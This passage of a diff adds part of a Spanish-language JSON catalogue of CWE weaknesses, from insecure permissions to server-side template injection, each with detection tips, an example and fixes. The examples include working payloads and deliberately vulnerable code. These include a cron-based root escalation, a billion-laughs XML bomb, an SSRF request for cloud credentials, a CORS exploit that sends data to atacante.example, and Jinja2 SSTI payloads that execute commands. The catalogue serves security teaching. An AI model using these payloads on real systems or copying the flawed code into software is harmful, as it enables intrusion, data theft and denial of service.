+    "que_es": "El producto crea o instala recursos importantes (ejecutables, scripts, configuración, claves privadas, servicios, claves de registro) con permisos demasiado abiertos, como chmod 777 o «Todos: control total». Si un usuario sin privilegios puede modificar algo que luego ejecuta un proceso privilegiado, consigue escalar privilegios. Si puede leerlo, obtiene secretos. Es una de las primeras cosas que se revisan en la fase de escalada de privilegios de una máquina de CTF, tanto en Linux como en Windows.",
+    "como_reconocerlo": [
+      "En Linux: find / -writable -type f 2>/dev/null, scripts de cron o servicios escribibles por otros usuarios, /etc/shadow legible.",
+      "En Windows: icacls sobre carpetas de servicios y de Program Files, accesschk de Sysinternals, servicios con binPath modificable.",
+      "Ficheros de configuración o claves (.pem, id_rsa, .env) legibles por todos.",
+      "Herramientas como linPEAS, winPEAS o PowerUp señalan estos permisos automáticamente."
+    ],
+    "ejemplo": "$ ls -l /opt/app/backup.sh\n-rwxrwxrwx 1 root root 214 mar  1 02:00 /opt/app/backup.sh   # lo ejecuta cron como root\n\n$ echo 'cp /bin/bash /tmp/rootbash; chmod +s /tmp/rootbash' >> /opt/app/backup.sh\n# Tras la siguiente ejecución del cron:\n$ /tmp/rootbash -p\n# whoami\nroot",
+    "como_arreglarlo": [
+      "Asignar los permisos mínimos al crear ficheros (umask restrictiva) e instalar con propietario root y sin escritura para otros.",
+      "Revisar los permisos de servicios, tareas programadas y carpetas de instalación en Windows.",
+      "Proteger claves y configuración con permisos de solo lectura para el usuario del servicio (chmod 600).",
+      "Auditar periódicamente los permisos con herramientas automáticas."
+    ],
+    "owasp": "A01:2021 – Pérdida de control de acceso",
+    "relacionados": [
+      "CWE-269",
+      "CWE-284",
+      "CWE-59",
+      "CWE-16"
+    ]
+  },
+  {
+    "id": "CWE-754",
+    "nombre": "Comprobación incorrecta de condiciones excepcionales",
+    "nombre_en": "Improper Check for Unusual or Exceptional Conditions",
+    "resumen": "El programa no prevé bien errores o situaciones raras, y actúa de forma insegura cuando ocurren.",
+    "que_es": "El código supone que todo irá bien y no comprueba, o comprueba mal, los casos excepcionales: una reserva de memoria que falla, un fichero que no existe, una excepción en mitad de una verificación, una respuesta vacía de otro servicio. El peligro aparece cuando el programa «falla abierto»: ante un error, continúa como si la comprobación hubiera ido bien. Así se pueden saltar controles de seguridad, dejar el sistema en un estado inconsistente o provocar caídas. Muchos CVE de denegación de servicio y algunos bypass de autenticación vienen de aquí.",
+    "como_reconocerlo": [
+      "Provocar errores en mitad de un flujo de seguridad: tokens malformados, parámetros vacíos, tipos incorrectos, valores nulos.",
+      "Ver si un error de un servicio externo (timeout, respuesta vacía) hace que la aplicación permita el acceso.",
+      "En el código, bloques try/except o catch vacíos, o que devuelven éxito por defecto.",
+      "Valores de retorno de funciones que pueden fallar (malloc, read, setuid) que no se comprueban."
+    ],
+    "ejemplo": "def comprobar_token(token):\n    try:\n        if not verificar_firma(token):\n            return False\n    except Exception:\n        pass            # si la verificación lanza una excepción, se ignora\n    return True         # ...y el token se da por bueno\n\n# Un token malformado que hace fallar verificar_firma() pasa el control",
+    "como_arreglarlo": [
+      "Fallar cerrado: ante cualquier error en un control de seguridad, denegar.",
+      "Comprobar todos los valores de retorno y manejar las excepciones de forma específica, nunca con catch vacíos.",
+      "Probar los caminos de error en los tests (entradas vacías, nulas, malformadas, servicios caídos).",
+      "Registrar los errores inesperados para detectarlos."
+    ],
+    "owasp": "",
+    "relacionados": [
+      "CWE-476",
+      "CWE-209",
+      "CWE-287",
+      "CWE-20"
+    ]
+  },
+  {
+    "id": "CWE-770",
+    "nombre": "Reserva de recursos sin límites",
+    "nombre_en": "Allocation of Resources Without Limits or Throttling",
+    "resumen": "El programa reserva recursos a petición del usuario sin poner un máximo, lo que permite agotarlos.",
+    "que_es": "La aplicación crea objetos, hilos, conexiones, ficheros o reservas de memoria según lo que pide el cliente, sin limitar cuántos ni de qué tamaño. Un atacante puede pedir cantidades enormes o repetir la petición muchas veces hasta agotar el servidor. Ejemplos: un parámetro de cantidad que decide cuántos elementos se generan, una API sin límite de peticiones o un servidor que acepta conexiones sin tope. Es una variante concreta de CWE-400 y el resultado típico es la denegación de servicio, aunque la falta de límites también facilita la fuerza bruta.",
+    "como_reconocerlo": [
+      "Parámetros que deciden cuántos elementos se crean o devuelven (cantidad, limit, size, count, page_size).",
+      "Endpoints sin límite de tasa: muchas peticiones seguidas nunca devuelven 429.",
+      "Consultas GraphQL con alias o lotes que multiplican el trabajo en una sola petición.",
+      "En el código, bucles o reservas cuyo tamaño viene directamente de la entrada."
+    ],
+    "ejemplo": "@app.route('/api/miniaturas', methods=['POST'])\ndef miniaturas():\n    n = int(request.form['cantidad'])     # el cliente decide cuántas\n    return [generar_miniatura(i) for i in range(n)]\n\nPOST /api/miniaturas\ncantidad=100000000      → el proceso se queda sin memoria",
+    "como_arreglarlo": [
+      "Poner un máximo a cada valor que determine cuántos recursos se reservan.",
+      "Limitar la tasa de peticiones por usuario, IP y endpoint.",
+      "Limitar conexiones, tamaño de cuerpo y tiempo de ejecución en el servidor y el proxy.",
+      "Usar colas y trabajos en segundo plano para tareas pesadas, con límites por usuario."
+    ],
+    "owasp": "",
+    "relacionados": [
+      "CWE-400",
+      "CWE-307",
+      "CWE-776"
+    ]
+  },
+  {
+    "id": "CWE-776",
+    "nombre": "Expansión de entidades XML (billion laughs)",
+    "nombre_en": "Improper Restriction of Recursive Entity References in DTDs",
+    "resumen": "El parser XML expande entidades anidadas sin límite, y un documento pequeño consume gigas de memoria.",
+    "que_es": "En XML se pueden definir entidades que contienen otras entidades. Si cada una referencia diez veces a la anterior, unos pocos niveles generan miles de millones de repeticiones. Un parser que expande las entidades sin límite intenta construir todo ese texto en memoria y deja el servicio sin recursos. Es el ataque conocido como «billion laughs» y basta con un documento de menos de 1 KB. El impacto es la denegación de servicio.",
+    "como_reconocerlo": [
+      "Endpoints o subidas que procesan XML (SOAP, SVG, DOCX, XLSX, feeds RSS).",
+      "Probar con pocos niveles de anidamiento y ver si el tiempo de respuesta crece mucho (sin tirar el servicio si el alcance no lo permite).",
+      "En el código, parsers con DTD habilitados y sin límites de expansión de entidades.",
+      "Bibliotecas XML antiguas sin protección por defecto."
+    ],
+    "ejemplo": "<?xml version=\"1.0\"?>\n<!DOCTYPE lolz [\n  <!ENTITY lol \"lol\">\n  <!ENTITY lol1 \"&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;\">\n  <!ENTITY lol2 \"&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;\">\n  <!-- ... igual hasta lol9 -->\n]>\n<lolz>&lol9;</lolz>\n\n10^9 repeticiones de «lol»: unos 3 GB en memoria a partir de menos de 1 KB",
+    "como_arreglarlo": [
+      "Desactivar los DTD en el parser si no se necesitan.",
+      "Usar bibliotecas que limiten la expansión de entidades (defusedxml en Python, límites de entidades en libxml2 y Java).",
+      "Limitar el tamaño de los documentos XML aceptados y el tiempo de procesado.",
+      "Mantener actualizadas las bibliotecas XML."
+    ],
+    "owasp": "A05:2021 – Configuración de seguridad incorrecta",
+    "relacionados": [
+      "CWE-611",
+      "CWE-400",
+      "CWE-770",
+      "CWE-19"
+    ]
+  },
+  {
+    "id": "CWE-787",
+    "nombre": "Escritura fuera de límites",
+    "nombre_en": "Out-of-bounds Write",
+    "resumen": "El programa escribe datos antes del inicio o después del final de un búfer, corrompiendo memoria.",
+    "que_es": "Es la segunda del CWE Top 25 de 2024 (fue la primera de 2021 a 2023) y la base de los desbordamientos de búfer clásicos. El programa copia o escribe datos en un búfer sin comprobar que caben, o calcula mal el índice. La escritura pisa otras variables, metadatos del heap o la dirección de retorno de la función. Un atacante que controle lo que se escribe puede redirigir la ejecución y ejecutar código, o al menos tirar el programa. Es típica en C y C++, en firmware y en parsers de formatos binarios.",
+    "como_reconocerlo": [
+      "Funciones de copia sin límite: strcpy, strcat, sprintf, gets, scanf(\"%s\"), memcpy con longitud de la entrada.",
+      "Bucles con <= en lugar de < (errores de uno, off-by-one) o índices calculados a partir de la entrada.",
+      "Fuzzing con AddressSanitizer: heap-buffer-overflow WRITE o stack-buffer-overflow.",
+      "En CTF, mandar una cadena con patrón cíclico (cyclic de pwntools) y ver qué valor acaba en el registro de instrucción."
+    ],
+    "ejemplo": "void leer_nombre(void) {\n    char buf[16];\n    gets(buf);              // no hay límite: con más de 15 caracteres se sale del búfer\n}\n\n// Error de uno (off-by-one)\nchar buf[16];\nfor (int i = 0; i <= 16; i++)\n    buf[i] = entrada[i];    // escribe buf[16], un byte fuera",
+    "como_arreglarlo": [
+      "Validar el tamaño de destino antes de cada escritura y usar funciones con límite (fgets, snprintf, strlcpy).",
+      "Usar contenedores con comprobación de límites o lenguajes seguros en memoria.",
+      "Compilar con mitigaciones: canarios de pila, FORTIFY_SOURCE, ASLR, NX, PIE, CFI.",
+      "Integrar fuzzing con sanitizers en el desarrollo."
+    ],
+    "owasp": "",
+    "relacionados": [
+      "CWE-119",
+      "CWE-125",
+      "CWE-190",
+      "CWE-416"
+    ]
+  },
+  {
+    "id": "CWE-798",
+    "nombre": "Credenciales embebidas en el código",
+    "nombre_en": "Use of Hard-coded Credentials",
+    "resumen": "Contraseñas, claves de API o claves criptográficas están escritas directamente en el código o en el firmware.",
+    "que_es": "El producto incluye credenciales fijas en su código, binarios, firmware o aplicaciones móviles: contraseñas de bases de datos, cuentas de administración ocultas, claves de API o claves de cifrado. Son iguales en todas las instalaciones, el usuario no puede cambiarlas y cualquiera que extraiga el binario o lea el repositorio las obtiene. Es un clásico en routers, cámaras y apps Android, y también en repositorios públicos de GitHub. El atacante entra con esas credenciales en todos los dispositivos afectados o usa las claves para acceder a servicios en la nube.",
+    "como_reconocerlo": [
+      "Buscar con strings, grep o herramientas como trufflehog y gitleaks en código, historial de git, binarios y APKs descompilados (jadx).",
+      "Revisar firmware extraído (binwalk) en busca de /etc/shadow con hashes fijos, cuentas ocultas o claves privadas.",
+      "Cadenas que parecen secretos: password=, apikey, AKIA (claves de AWS), -----BEGIN PRIVATE KEY-----.",
+      "Ficheros de JavaScript del cliente con claves de servicios de terceros."
+    ],
+    "ejemplo": "# Código del servicio\nconn = psycopg2.connect(host='db.interna', user='admin', password='admin123')\n\n# Búsqueda en un APK descompilado\n$ jadx -d app_src app.apk\n$ grep -rniE \"api_key|password|secret\" app_src/",
+    "como_arreglarlo": [
+      "Sacar los secretos del código: variables de entorno o un gestor de secretos (Vault, AWS Secrets Manager).",
+      "Generar credenciales únicas por dispositivo o instalación y obligar a cambiarlas en el primer uso.",
+      "Escanear los repositorios en cada commit (gitleaks, trufflehog) y bloquear la subida de secretos.",
+      "Si un secreto se ha publicado, rotarlo de inmediato: borrarlo del repositorio no basta."
+    ],
+    "owasp": "A07:2021 – Fallos de identificación y autenticación",
+    "relacionados": [
+      "CWE-521",
+      "CWE-287",
+      "CWE-532",
+      "CWE-200"
+    ]
+  },
+  {
+    "id": "CWE-862",
+    "nombre": "Falta de autorización",
+    "nombre_en": "Missing Authorization",
+    "resumen": "La aplicación no comprueba si el usuario tiene permiso para hacer una acción o ver un recurso.",
+    "que_es": "El usuario está autenticado, pero el servidor no verifica si su rol o sus permisos le permiten acceder a lo que pide. Basta con conocer la ruta para usar funciones de administrador, ver datos de otros o hacer acciones reservadas. Pasa cuando la autorización se olvida en algunos endpoints, sobre todo en APIs nuevas o en rutas que «no aparecen en el menú». Es una de las debilidades más frecuentes en bug bounty y el núcleo de la categoría A01 de OWASP.",
+    "como_reconocerlo": [
+      "Repetir peticiones de administración con la sesión de un usuario normal y ver si funcionan.",
+      "Buscar endpoints en el JavaScript, en la documentación de la API o en versiones antiguas (/api/v1/admin/...).",
+      "Usar dos cuentas de distinto rol con la extensión Autorize de Burp para detectar diferencias.",
+      "En el código, rutas con decorador de login pero sin ninguna comprobación de rol o permiso."
+    ],
+    "ejemplo": "# Flask: comprueba que hay sesión, pero no el rol\n@app.route('/admin/borrar_usuario', methods=['POST'])\n@login_required\ndef borrar_usuario():\n    Usuario.query.filter_by(id=request.form['id']).delete()\n    db.session.commit()\n    return 'ok'\n\n# Cualquier usuario registrado puede borrar a otros",
+    "como_arreglarlo": [
+      "Denegar por defecto: cada endpoint debe declarar qué permiso necesita.",
+      "Centralizar la autorización en middleware, decoradores o políticas, no en el código de cada función.",
+      "Comprobar en el servidor el rol y la propiedad del recurso en cada petición.",
+      "Incluir pruebas automáticas de autorización con usuarios de distintos roles."
+    ],
+    "owasp": "A01:2021 – Pérdida de control de acceso",
+    "relacionados": [
+      "CWE-863",
+      "CWE-639",
+      "CWE-284",
+      "CWE-306"
+    ]
+  },
+  {
+    "id": "CWE-863",
+    "nombre": "Autorización incorrecta",
+    "nombre_en": "Incorrect Authorization",
+    "resumen": "La aplicación comprueba permisos, pero lo hace mal y la comprobación se puede saltar.",
+    "que_es": "A diferencia de la falta de autorización, aquí sí hay un control, pero está mal implementado: compara con el dato equivocado, no cubre todas las variantes de una ruta, confía en información que manda el cliente o no tiene en cuenta todos los casos. Ejemplos típicos son filtros por ruta que se saltan cambiando mayúsculas o añadiendo caracteres, roles leídos de una cabecera o comprobaciones que solo se hacen en el primer paso de un proceso. El atacante accede a funciones o datos que el control pretendía proteger.",
+    "como_reconocerlo": [
+      "Variar la ruta protegida: mayúsculas, barras dobles, /./, %2e, punto y coma (/admin;/), extensiones.",
+      "Cambiar valores que el servidor usa para decidir: cabeceras (X-Role, X-Original-URL), campos ocultos, claims del token.",
+      "En procesos de varios pasos, ir directamente al último paso sin pasar por los anteriores.",
+      "En el código, comprobaciones con startswith, comparaciones de cadenas sin normalizar o lógica con condiciones invertidas."
+    ],
+    "ejemplo": "# Middleware que protege /admin\nif request.path.startswith('/admin') and not usuario.es_admin:\n    abort(403)\n\n# Si el enrutador no distingue mayúsculas, pero el filtro sí:\nGET /Admin/usuarios     → 200 OK\n# Otras variantes según el servidor: //admin/usuarios, /admin;/usuarios",
+    "como_arreglarlo": [
+      "Hacer la autorización sobre el recurso ya resuelto por el enrutador, no sobre la ruta en texto.",
+      "Normalizar las rutas y valores antes de compararlos.",
+      "Tomar roles y permisos solo de la sesión o del token verificado en el servidor.",
+      "Comprobar la autorización en cada paso de un proceso, no solo en el primero."
+    ],
+    "owasp": "A01:2021 – Pérdida de control de acceso",
+    "relacionados": [
+      "CWE-862",
+      "CWE-639",
+      "CWE-284",
+      "CWE-288"
+    ]
+  },
+  {
+    "id": "CWE-915",
+    "nombre": "Asignación masiva (mass assignment)",
+    "nombre_en": "Improperly Controlled Modification of Dynamically-Determined Object Attributes",
+    "resumen": "La aplicación copia todos los campos que envía el cliente a un objeto, incluidos los que no debería poder cambiar.",
+    "que_es": "Muchos frameworks permiten actualizar un modelo directamente con el cuerpo de la petición. Si no se limita qué atributos se aceptan, el atacante puede añadir campos que no aparecen en el formulario, como rol, is_admin, saldo o verificado. Pasa por usar el objeto de la petición tal cual en operaciones de creación o actualización. El resultado suele ser escalada de privilegios o manipulación de datos de negocio. Es un hallazgo habitual en APIs REST de bug bounty.",
+    "como_reconocerlo": [
+      "Mirar las respuestas de la API para descubrir nombres de campos internos (role, isAdmin, credit, verified) y añadirlos en peticiones de registro o edición.",
+      "Probar también en objetos anidados (\"user\": {\"role\": \"admin\"}) y con distintos métodos (PUT, PATCH, POST).",
+      "Comparar el objeto antes y después de la petición para ver si el campo ha cambiado.",
+      "En el código, update(req.body), Model.create(params) o setters automáticos sin lista de campos permitidos."
+    ],
+    "ejemplo": "// Node.js + Mongoose\napp.put('/api/usuarios/me', async (req, res) => {\n  await Usuario.findByIdAndUpdate(req.user.id, req.body);\n  res.sendStatus(204);\n});\n\nPUT /api/usuarios/me\n{\"nombre\": \"Ana\", \"rol\": \"admin\"}      → ahora Ana es administradora",
+    "como_arreglarlo": [
+      "Usar listas de campos permitidos (strong parameters en Rails, DTO o esquemas de validación).",
+      "Separar los modelos de entrada de la API de los modelos de base de datos.",
+      "Marcar como de solo lectura los atributos sensibles en el framework.",
+      "Probar los endpoints de creación y edición con campos extra."
+    ],
+    "owasp": "A08:2021 – Fallos en la integridad del software y de los datos",
+    "relacionados": [
+      "CWE-1321",
+      "CWE-269",
+      "CWE-862",
+      "CWE-20"
+    ]
+  },
+  {
+    "id": "CWE-916",
+    "nombre": "Hash de contraseñas con poco coste computacional",
+    "nombre_en": "Use of Password Hash With Insufficient Computational Effort",
+    "resumen": "Las contraseñas se guardan con un hash rápido (MD5, SHA-1, SHA-256 sin más), que se puede crackear a gran velocidad.",
+    "que_es": "Para guardar contraseñas no basta con aplicarles un hash: hace falta una función lenta a propósito y con sal, de forma que cada intento cueste tiempo y memoria. Si se usa MD5, SHA-1 o SHA-256 directamente, aunque sea con sal, una GPU puede probar miles de millones de contraseñas por segundo. Cuando la base de datos se filtra (por una inyección SQL o una copia de seguridad expuesta), el atacante recupera la mayoría de contraseñas en poco tiempo y las reutiliza en otros servicios. Sin sal, además, sirven tablas precalculadas.",
+    "como_reconocerlo": [
+      "Hashes en la base de datos de 32, 40 o 64 caracteres hexadecimales (MD5, SHA-1, SHA-256) en lugar de formatos como $2b$, $argon2id$ o $scrypt$.",
+      "En el código, md5(password), sha1(password) o hashlib.sha256(password) para guardar contraseñas.",
+      "Dos usuarios con la misma contraseña tienen el mismo hash (no hay sal).",
+      "Identificar el tipo con hashid o name-that-hash y probar con hashcat o John the Ripper."
+    ],
+    "ejemplo": "hash = hashlib.sha256(password.encode()).hexdigest()    # rápido y sin sal\nguardar(usuario, hash)\n\n# Tras una filtración:\n$ hashcat -m 1400 hashes.txt rockyou.txt\n# Una GPU actual prueba miles de millones de SHA-256 por segundo",
+    "como_arreglarlo": [
+      "Usar Argon2id, scrypt o bcrypt con parámetros de coste actuales (o PBKDF2 con muchas iteraciones si hace falta compatibilidad FIPS).",
+      "Usar las funciones del framework para contraseñas (password_hash en PHP, Django, Spring Security), que ya incluyen sal.",
+      "Migrar los hashes antiguos rehaciéndolos cuando el usuario inicie sesión.",
+      "Revisar y subir los parámetros de coste con el tiempo."
+    ],
+    "owasp": "A02:2021 – Fallos criptográficos",
+    "relacionados": [
+      "CWE-328",
+      "CWE-327",
+      "CWE-521"
+    ]
+  },
+  {
+    "id": "CWE-918",
+    "nombre": "Server-side request forgery (SSRF)",
+    "nombre_en": "Server-Side Request Forgery",
+    "resumen": "El servidor hace peticiones a una URL que controla el atacante, incluidas direcciones internas.",
+    "que_es": "La aplicación descarga contenido de una URL que proporciona el usuario: vistas previas de enlaces, importación de ficheros, webhooks, generación de PDF o conversores de imágenes. Si no se restringe el destino, el atacante puede hacer que el servidor acceda a recursos internos que no son accesibles desde fuera: paneles de administración, bases de datos, servicios en localhost o el servicio de metadatos de la nube. En la nube esto suele terminar con el robo de credenciales temporales (169.254.169.254). A veces la respuesta no se muestra (SSRF ciega), pero se puede detectar con peticiones hacia un dominio propio.",
+    "como_reconocerlo": [
+      "Parámetros que contienen URL o nombres de host: url=, image=, webhook=, callback=, feed=, pdf=.",
+      "Apuntar a un dominio propio (Burp Collaborator, interactsh) para confirmar que el servidor hace la petición.",
+      "Probar destinos internos: 127.0.0.1, localhost, 169.254.169.254, rangos privados, y bypasses (0, 2130706433, [::1], DNS que resuelve a IP interna, redirecciones).",
+      "Generadores de PDF o HTML que cargan recursos (<iframe>, <img>) desde el contenido del usuario."
+    ],
+    "ejemplo": "@app.route('/vista_previa')\ndef vista_previa():\n    return requests.get(request.args['url']).content\n\nGET /vista_previa?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/\n→ nombre del rol de la instancia y, en la siguiente petición, sus claves temporales\n  (si la instancia usa IMDSv1)",
+    "como_arreglarlo": [
+      "Permitir solo destinos de una lista de permitidos (dominios y esquemas concretos).",
+      "Resolver el nombre y bloquear direcciones internas, de loopback y de enlace local, comprobando también tras cada redirección.",
+      "Hacer las peticiones salientes desde un componente aislado sin acceso a la red interna.",
+      "En la nube, exigir IMDSv2 y dar a las instancias los permisos mínimos."
+    ],
+    "owasp": "A10:2021 – Falsificación de peticiones del lado del servidor (SSRF)",
+    "relacionados": [
+      "CWE-601",
+      "CWE-611",
+      "CWE-20"
+    ]
+  },
+  {
+    "id": "CWE-942",
+    "nombre": "Política CORS o cross-domain permisiva",
+    "nombre_en": "Permissive Cross-domain Security Policy with Untrusted Domains",
+    "resumen": "La política entre dominios (CORS, crossdomain.xml) permite que webs ajenas lean respuestas que deberían ser privadas.",
+    "que_es": "Por defecto, el navegador impide que una web lea las respuestas de otra (política del mismo origen). CORS permite relajar esa regla de forma controlada, pero si el servidor refleja cualquier Origin o acepta orígenes como null junto con Access-Control-Allow-Credentials: true, cualquier web puede hacer peticiones con la sesión de la víctima y leer la respuesta. Lo mismo pasa con los antiguos ficheros crossdomain.xml de Flash con dominio *. El atacante roba datos personales, tokens o claves de API de la víctima simplemente haciendo que visite su web.",
+    "como_reconocerlo": [
+      "Enviar Origin: https://atacante.example y ver si la respuesta lo refleja en Access-Control-Allow-Origin.",
+      "Comprobar si a la vez aparece Access-Control-Allow-Credentials: true (sin esa cabecera, el impacto con cookies es mucho menor).",
+      "Probar Origin: null y variantes de dominio (victima.example.atacante.com, atacantevictima.example) contra validaciones con regex débiles.",
+      "Recordar que Access-Control-Allow-Origin: * no permite enviar credenciales: el navegador lo bloquea."
+    ],
+    "ejemplo": "Petición:\nGET /api/perfil\nOrigin: https://atacante.example\n\nRespuesta:\nAccess-Control-Allow-Origin: https://atacante.example\nAccess-Control-Allow-Credentials: true\n\n// En la web del atacante\nfetch('https://victima.example/api/perfil', { credentials: 'include' })\n  .then(r => r.text())\n  .then(d => fetch('https://atacante.example/log?d=' + encodeURIComponent(d)));",
+    "como_arreglarlo": [
+      "Permitir solo orígenes de una lista fija y compararlos de forma exacta, sin regex permisivas.",
+      "No aceptar el origen null ni reflejar el Origin recibido.",
+      "Activar Access-Control-Allow-Credentials solo cuando haga falta y con orígenes concretos.",
+      "Retirar ficheros crossdomain.xml y clientaccesspolicy.xml con comodines."
+    ],
+    "owasp": "A05:2021 – Configuración de seguridad incorrecta",
+    "relacionados": [
+      "CWE-16",
+      "CWE-352",
+      "CWE-200"
+    ]
+  },
+  {
+    "id": "CWE-1021",
+    "nombre": "Clickjacking",
+    "nombre_en": "Improper Restriction of Rendered UI Layers or Frames",
+    "resumen": "La web se puede cargar dentro de un iframe invisible y engañar al usuario para que haga clic donde no quiere.",
+    "que_es": "Si la aplicación no impide que otras webs la incrusten en un iframe, el atacante puede cargarla de forma transparente encima de su propia página y colocar un botón atractivo justo donde está un botón sensible de la web real. La víctima cree que pulsa en la página del atacante, pero en realidad confirma una acción en la aplicación legítima con su sesión. Se usa para borrar cuentas, cambiar ajustes, dar permisos o hacer «me gusta». Para que funcione, la sesión debe enviarse dentro del iframe, lo que hoy suele requerir cookies con SameSite=None.",
+    "como_reconocerlo": [
+      "Comprobar si las respuestas incluyen X-Frame-Options o Content-Security-Policy con frame-ancestors.",
+      "Crear una página de prueba con <iframe src=\"https://victima.example/ajustes\"> y ver si carga.",
+      "Valorar si la página incrustable tiene acciones sensibles de un solo clic (sin confirmaciones ni datos que escribir).",
+      "Comprobar si las cookies de sesión se envían en contexto de terceros (SameSite=None)."
+    ],
+    "ejemplo": "<style>\n  iframe { position:absolute; top:0; left:0; width:800px; height:600px;\n           opacity:0.0001; z-index:2; }\n  button { position:absolute; top:300px; left:400px; z-index:1; }\n</style>\n<button>Reclama tu premio</button>\n<iframe src=\"https://victima.example/cuenta/borrar\"></iframe>",
+    "como_arreglarlo": [
+      "Enviar Content-Security-Policy: frame-ancestors 'self' (o 'none') en todas las páginas.",
+      "Añadir X-Frame-Options: DENY o SAMEORIGIN para navegadores antiguos.",
+      "Usar cookies de sesión con SameSite=Lax o Strict.",
+      "Pedir confirmación o reautenticación en acciones sensibles."
+    ],
+    "owasp": "A04:2021 – Diseño inseguro",
+    "relacionados": [
+      "CWE-352",
+      "CWE-16",
+      "CWE-79"
+    ]
+  },
+  {
+    "id": "CWE-1321",
+    "nombre": "Prototype pollution",
+    "nombre_en": "Improperly Controlled Modification of Object Prototype Attributes",
+    "resumen": "En JavaScript, el atacante consigue añadir propiedades a Object.prototype y así afectan a todos los objetos de la aplicación.",
+    "que_es": "En JavaScript los objetos heredan propiedades de su prototipo. Si una función fusiona, clona o asigna propiedades de forma recursiva a partir de datos del usuario sin filtrar claves como __proto__, constructor o prototype, el atacante puede modificar Object.prototype. A partir de ahí, cualquier objeto que no tenga esa propiedad definida la «hereda» con el valor del atacante. Según el código, esto permite saltarse comprobaciones (isAdmin), provocar XSS en el navegador o llegar a ejecución de código en Node.js mediante gadgets en bibliotecas.",
+    "como_reconocerlo": [
+      "Endpoints que aceptan JSON y lo fusionan con objetos de configuración u opciones (merge, extend, defaultsDeep, set por ruta).",
+      "Enviar {\"__proto__\": {\"prueba\": \"x\"}} o {\"constructor\": {\"prototype\": {\"prueba\": \"x\"}}} y comprobar si aparece la propiedad en otros objetos.",
+      "En el navegador, probar parámetros como ?__proto__[prueba]=x y mirar Object.prototype.prueba en la consola (DOM Invader de Burp ayuda).",
+      "Versiones vulnerables de lodash, jQuery.extend profundo, minimist y bibliotecas de fusión similares."
+    ],
+    "ejemplo": "function merge(destino, origen) {\n  for (const k in origen) {\n    if (typeof origen[k] === 'object') merge(destino[k] ??= {}, origen[k]);\n    else destino[k] = origen[k];\n  }\n}\n\nmerge({}, JSON.parse('{\"__proto__\": {\"isAdmin\": true}}'));\nconsole.log({}.isAdmin);   // true: ahora todos los objetos «son admin»",
+    "como_arreglarlo": [
+      "Rechazar las claves __proto__, constructor y prototype al fusionar o asignar por ruta.",
+      "Usar objetos sin prototipo (Object.create(null)) o Map para datos que vienen del usuario.",
+      "Validar el JSON con un esquema que no permita propiedades adicionales.",
+      "Actualizar las bibliotecas afectadas y, en Node.js, valorar --disable-proto=delete o congelar Object.prototype."
+    ],
+    "owasp": "A08:2021 – Fallos en la integridad del software y de los datos",
+    "relacionados": [
+      "CWE-915",
+      "CWE-94",
+      "CWE-79"
+    ]
+  },
+  {
+    "id": "CWE-1333",
+    "nombre": "ReDoS (expresiones regulares ineficientes)",
+    "nombre_en": "Inefficient Regular Expression Complexity",
+    "resumen": "Una expresión regular mal diseñada tarda un tiempo exponencial con ciertas entradas y bloquea el proceso.",
+    "que_es": "Los motores de expresiones regulares con backtracking (JavaScript, Python, Java, .NET, PCRE) pueden necesitar un número exponencial de pasos con patrones que tienen cuantificadores anidados o alternativas que se solapan, como (a+)+ o (a|a)*. Con una entrada preparada, que casi coincide pero falla al final, una sola comprobación puede tardar segundos o minutos. En Node.js, donde hay un único hilo principal, eso bloquea el servidor entero. Es una forma barata de denegación de servicio y aparece con frecuencia en bibliotecas de validación.",
+    "como_reconocerlo": [
+      "Expresiones con cuantificadores anidados ((x+)+, (x*)*, (x+)*) o alternativas solapadas aplicadas a datos del usuario.",
+      "Enviar cadenas largas que casi coinciden y terminan con un carácter que hace fallar la coincidencia, y medir el tiempo de respuesta.",
+      "Usar analizadores como recheck, safe-regex o regexploit sobre las expresiones del código.",
+      "Validaciones de email, URL o formatos complejos hechas con una sola regex muy grande."
+    ],
+    "ejemplo": "const re = /^(a+)+$/;\nre.test('a'.repeat(30) + '!');\n// El motor prueba todas las formas de repartir las «a» entre los grupos\n// antes de fallar: del orden de 2^30 pasos y el hilo de Node se queda bloqueado",
+    "como_arreglarlo": [
+      "Reescribir las expresiones sin cuantificadores anidados ni alternativas ambiguas.",
+      "Limitar la longitud de la entrada antes de aplicar la expresión.",
+      "Usar motores sin backtracking cuando sea posible (RE2, re2 para Node.js, el motor de Rust o Go).",
+      "Aplicar tiempos máximos de ejecución (por ejemplo, el timeout de Regex en .NET)."
+    ],
+    "owasp": "",
+    "relacionados": [
+      "CWE-400",
+      "CWE-770",
+      "CWE-20"
+    ]
+  },
+  {
+    "id": "CWE-1336",
+    "nombre": "Inyección en plantillas del servidor (SSTI)",
+    "nombre_en": "Improper Neutralization of Special Elements Used in a Template Engine",
+    "resumen": "Datos del usuario se interpretan como parte de una plantilla del servidor, lo que suele permitir ejecutar código.",
+    "que_es": "Los motores de plantillas (Jinja2, Twig, Freemarker, Velocity, ERB, Handlebars...) tienen su propia sintaxis para expresiones. Si la aplicación construye la plantilla concatenando datos del usuario, en lugar de pasarlos como variables, el atacante puede escribir expresiones que el motor evalúa en el servidor. Desde ahí, accediendo a objetos internos del lenguaje, se llega casi siempre a ejecución remota de código. Aparece en plantillas de correo personalizables, vistas previas y mensajes de error que incluyen la entrada del usuario.",
+    "como_reconocerlo": [
+      "Meter expresiones de prueba como {{7*7}}, ${7*7}, <%= 7*7 %> o #{7*7} y buscar 49 en la respuesta.",
+      "Distinguir el motor con payloads diferenciadores ({{7*'7'}} da 7777777 en Jinja2 y 49 en Twig).",
+      "Funcionalidades donde el usuario edita plantillas, asuntos de correo, firmas o nombres que se renderizan en el servidor.",
+      "En el código, render_template_string, Template(entrada) o equivalentes con texto del usuario concatenado."
+    ],
+    "ejemplo": "# Flask + Jinja2\n@app.route('/hola')\ndef hola():\n    return render_template_string('Hola ' + request.args['nombre'])\n\nGET /hola?nombre={{7*7}}          → Hola 49\nGET /hola?nombre={{ cycler.__init__.__globals__.os.popen('id').read() }}\n→ Hola uid=1000(app) gid=1000(app) ...",
+    "como_arreglarlo": [
+      "Pasar siempre los datos del usuario como variables de la plantilla, nunca como parte de su texto.",
+      "Si los usuarios deben poder editar plantillas, usar un motor sin lógica (Mustache) o el modo sandbox del motor.",
+      "Validar la entrada y rechazar delimitadores del motor cuando no sean necesarios.",
+      "Ejecutar el servicio con privilegios mínimos y aislado."
+    ],
+    "owasp": "A03:2021 – Inyección",
+    "relacionados": [
+      "CWE-94",
+      "CWE-74",
